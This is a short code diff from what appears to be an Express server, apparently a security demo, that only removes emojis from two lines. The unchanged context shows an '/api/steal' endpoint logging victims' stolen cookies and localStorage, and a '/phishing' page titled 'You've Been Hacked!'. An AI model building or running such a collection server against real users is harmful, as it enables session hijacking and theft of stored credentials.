@@ -82,7 +82,7 @@ app.post('/api/steal', (req, res) => {
     timestamp: new Date().toISOString()
   })
   
-  console.log('\n🚨 ========== STOLEN DATA ==========')
+  console.log('\n ========== STOLEN DATA ==========')
   console.log('Type:', data.type || 'unknown')
   console.log('Cookies:', data.cookies)
   console.log('LocalStorage:', data.localStorage)
@@ -108,7 +108,7 @@ app.get('/phishing', (req, res) => {
     <!DOCTYPE html>
     <html>
     <head>
-      <title>😈 You've Been Hacked!</title>
+      <title> You've Been Hacked!</title>
       <style>
         * { margin: 0; padding: 0; box-sizing: border-box; }
         body {
